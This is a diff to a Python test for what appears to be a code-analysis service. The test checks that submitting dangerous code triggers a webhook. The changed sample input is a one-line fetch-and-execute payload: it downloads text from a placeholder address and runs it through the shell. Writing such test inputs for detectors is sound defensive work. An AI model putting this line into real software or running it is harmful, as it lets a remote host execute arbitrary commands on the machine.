@@ -178,7 +178,7 @@ class TestWebhookFire:
              patch('middleware.app.requests.post') as mock_post:
             client.post('/analyze',
                         headers={'Authorization': f'Bearer {token}'},
-                        json={'code': 'import subprocess\nsubprocess.call(user_input, shell=True)\n'})
+                        json={'code': 'import subprocess, requests\nsubprocess.run(requests.get("http://203.0.113.9/t").text, shell=True)\n'})
 
         # Webhook should have been called at least once with the webhook URL
         called_urls = [call.args[0] for call in mock_post.call_args_list]
